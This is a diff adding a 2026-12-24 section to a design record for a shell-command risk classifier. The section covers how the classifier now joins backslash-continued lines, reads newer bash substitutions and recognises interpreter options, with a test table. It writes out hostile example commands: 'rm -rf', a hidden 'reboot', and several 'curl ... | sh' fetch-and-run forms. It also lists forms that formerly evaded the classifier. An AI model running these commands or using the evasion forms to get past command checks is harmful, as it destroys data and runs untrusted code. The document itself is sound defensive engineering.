@@ -2,7 +2,9 @@
 
 - Status: Accepted
 - Date: 2026-12-14
-- Updated 2026-12-15: audit corrections (patterns version 19), see the section at the end.
+- Updated 2026-12-15: audit corrections (patterns version 19), see the section of that date.
+- Amended 2026-12-24: the patterns see the logical lines of the shell (patterns version 22), see
+  the last section.
 
 ## Context
 
@@ -392,3 +394,77 @@ tokenizer is linear (it replaces shlex, which was quadratic on a long token):
 Residuals: a key the classifier models differently from the client's line editor (`readline`
 bindings, `vi` mode) can still change the submitted line; files that a read script runs are
 named, not read.
+
+## 2026-12-24: patterns version 22
+
+The tier patterns match text, so a line that ends with a backslash has to be joined with the next
+one before they see it. Up to v0.6.0 that join did not follow the shell (A24-C1):
+
+- A backslash at the end of a comment joined the next line to the comment. `true # \` with
+  `reboot` on the next line was Tier 1.
+- The scripts that the relay reads were not joined. A script with `rm \` and `-rf /srv/data` on
+  the next line was Tier 1.
+
+Both are Tier 3 now. The reader of
+[ADR 0020](0020-confirmation-content-binding.md#reading-the-command-as-the-shell-does-2026-12-24)
+decides which backslash the shell removes. The patterns see each text by itself, the command first
+and then every script, so a quote that is left open in one does not change how the next one reads.
+
+The reference parser uses the same reader. If it leaves out text that the shell may run, for example
+because the nesting passes a bound, the call has the new reason `shell syntax not read in full` and
+counts at least as the opaque tier. `open` refuses nothing new.
+
+`bash` 5.3, which Ubuntu 26.04 ships, runs `${ command; }` and `${| command; }` as it runs `$(command)`
+(A24-C10). A command begins there for the patterns too now, and the call has that same reason. Up to
+v0.6.0 `echo ${ reboot; }` was Tier 1. It is Tier 3 now. `${reboot}` and `${x:-reboot}` name a variable
+and its default, so they stay Tier 1.
+
+To the shell, `<( )` and `>( )` are words. The parser reads them that way now:
+
+- A shell or an interpreter that gets its program from one has the reason
+  `a program from process substitution`, also behind a redirection. Up to v0.6.0
+  `bash <(curl https://example.org/x)` had it and `bash < <(curl https://example.org/x)` did not.
+- A shell that a pipe feeds has the reason `a program read from standard input` also when another
+  program that the parser knows starts it (`env`, `timeout`, `nohup`), behind `|&` or an assignment,
+  and in a group, a subshell, a loop or a `>( )`. Examples are `curl https://example.org/x | env sh`
+  and `curl https://example.org/x | (cd /tmp && sh)`. Up to v0.6.0 only a shell directly behind the
+  `|` or behind `sudo` had a reason. A24-C9 is about the forms that still have none.
+- What follows one that is an argument is an argument as well. Up to v0.6.0
+  `diff <(sort a) ./b.txt` named `./b.txt` as a program and so counted as hidden code, and
+  `xargs -a <(ls) -n 1 bash ./x.sh` did not name `./x.sh`.
+
+The parser also knows more options of other interpreters
+([ADR 0020](0020-confirmation-content-binding.md#reading-the-command-as-the-shell-does-2026-12-24)):
+
+- Code in the text has the reason `inline code` in every spelling of the option, also where v0.6.0
+  gave none, as for `lua -e 1`, `Rscript -e 1`, `php -B 1` and `deno eval 1`.
+- A program from standard input has its reason for `pwsh -Command -` too. For `awk -f -` and
+  `python3 -- -` v0.6.0 named a script `-` instead.
+- A file that an option loads is named also behind the code, as in `node -e 1 -r ./x.js`, and so is the
+  library in `enable -f ./x.so`. Both have the reason for a script or program.
+- A name with a version, such as `node24`, `php8.3` or `python3.14t`, is known, and so is `pypy3`.
+
+If a policy or the confirmation depends on its tier, a line typed into a session is no longer cut at
+4,096 characters before it is classified (A24-S17, UCA-18 of
+[ADR 0015](0015-signed-operator-approval.md#session-input-in-the-approval-view-2026-12-24)).
+
+The version also covers changes of the redactor, which affect no tier: in session input and `stdin` a
+value ends at a control character, it stands on the line of its keyword, the word behind an assignment
+or a redirect is not a value, and in `env_json` a value ends with its string (A24-S14 to A24-S16).
+Where shells do not agree on which quotes are a pair, no later quote counts. All of this is in
+[ADR 0015](0015-signed-operator-approval.md#session-input-in-the-approval-view-2026-12-24).
+
+| Unsafe control action | Constraint | Scenario and test |
+|---|---|---|
+| UCA-7, provided unsafely: a tier for other lines than the shell runs (H-1, H-2) | SC-14: the patterns see the logical lines of the shell, for the command and for every script that is read | CS-5, a comment that ends with a backslash: `test_the_classifier_sees_the_logical_lines`, `test_a_read_script_is_joined_before_it_is_classified`. The reverse, text that the shell keeps apart: `test_the_classifier_joins_only_what_the_shell_joins` |
+| UCA-8, provided unsafely: a tier that leaves out a command, because the shell runs it in a form that the patterns do not know (H-1, H-2) | SC-15: the patterns know each form that starts a command, and the call has a reason if the parser does not read the form | CS-6, `${ command; }` in a newer `bash`: `test_a_command_in_braces_counts`. The reverse, the name or the default of a variable: `test_the_name_or_the_value_of_a_variable_is_no_command` |
+
+The tests are in `tests/test_binding_syntax.py`, those for UCA-8 in `tests/test_classifier_v19.py`.
+Those for `<( )` are `test_a_program_from_a_process_substitution_has_one_reason` and, for the reverse,
+`test_a_process_substitution_that_holds_data_adds_no_reason`. For the interpreters it is
+`test_inline_code_has_its_reason_in_every_spelling`. About 7,200 other texts keep their
+tier: the strings of the test suite, the commands in the documentation and 699 scripts of an Ubuntu
+24.04 system.
+
+Residual: the patterns join lines as a POSIX shell does. A quoted command string, which a second
+shell reads, and text for PowerShell follow other rules, as before (A24-C7).
